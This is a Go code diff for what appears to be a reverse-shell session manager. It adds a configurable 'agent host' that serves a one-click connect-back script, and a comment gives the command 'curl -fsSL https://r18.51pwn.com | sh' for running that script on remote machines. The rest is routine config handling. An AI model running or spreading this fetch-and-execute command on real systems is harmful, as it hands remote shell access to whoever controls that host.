@@ -41,6 +41,9 @@ const (
 	DefaultPort = 4433
 	// DefaultTunnelCommand 本地快速隧道命令（临时测试用；命名隧道改成 cloudflared tunnel run）
 	DefaultTunnelCommand = "cloudflared tunnel --url tcp://127.0.0.1:4433"
+	// DefaultAgentHost 一键回连脚本的专用域名；该 Host 下任何路径都直接返回脚本，
+	// 供远端执行 curl -fsSL https://r18.51pwn.com | sh
+	DefaultAgentHost = "r18.51pwn.com"
 
 	maxSessions     = 120
 	maxHistoryBytes = 512 * 1024
@@ -85,7 +88,9 @@ type GitHubConfig struct {
 
 // Config 回连功能配置，持久化在 data/rsh.json
 type Config struct {
-	Hostname        string       `json:"hostname"`
+	Hostname string `json:"hostname"`
+	// AgentHost 脚本专用域名（默认 r18.51pwn.com）
+	AgentHost       string       `json:"agent_host"`
 	Bind            string       `json:"bind"`
 	Port            int          `json:"port"`
 	AutoStart       bool         `json:"auto_start"`
@@ -169,6 +174,7 @@ func Init(path string) error {
 	} else {
 		c = Config{
 			Hostname:        DefaultHostname,
+			AgentHost:       DefaultAgentHost,
 			Bind:            DefaultBind,
 			Port:            DefaultPort,
 			AutoStart:       true,
@@ -214,6 +220,9 @@ func Init(path string) error {
 func normalize(c *Config) {
 	if strings.TrimSpace(c.Hostname) == "" {
 		c.Hostname = DefaultHostname
+	}
+	if strings.TrimSpace(c.AgentHost) == "" {
+		c.AgentHost = DefaultAgentHost
 	}
 	if strings.TrimSpace(c.Bind) == "" {
 		c.Bind = DefaultBind
@@ -285,6 +294,9 @@ func setConfig(c Config) {
 func UpdateConfig(in Config) error {
 	if !hostnameRe.MatchString(strings.TrimSpace(in.Hostname)) {
 		return fmt.Errorf("隧道主机名不合法")
+	}
+	if v := strings.TrimSpace(in.AgentHost); v != "" && !hostnameRe.MatchString(v) {
+		return fmt.Errorf("脚本域名不合法")
 	}
 	if in.Port < 1 || in.Port > 65535 {
 		return fmt.Errorf("监听端口必须在 1-65535")
@@ -761,6 +773,11 @@ func Register(api *gin.RouterGroup, wsRoutes gin.IRoutes) {
 	wsRoutes.GET("/rsh/:id", HandleWS)
 }
 
+// AgentHost 脚本专用域名（Host 命中时任何路径都返回一键回连脚本）
+func AgentHost() string {
+	return strings.TrimSpace(ConfigCopy().AgentHost)
+}
+
 // StatusAPI 返回配置 + 运行状态 + 隧道 / GitHub 状态
 func StatusAPI(c *gin.Context) {
 	total, active := CountSessions()
@@ -783,6 +800,7 @@ func StatusAPI(c *gin.Context) {
 		"github":       GitHubStatus(),
 		"defaults": gin.H{
 			"hostname":       DefaultHostname,
+			"agent_host":     DefaultAgentHost,
 			"bind":           DefaultBind,
 			"port":           DefaultPort,
 			"tunnel_command": DefaultTunnelCommand,
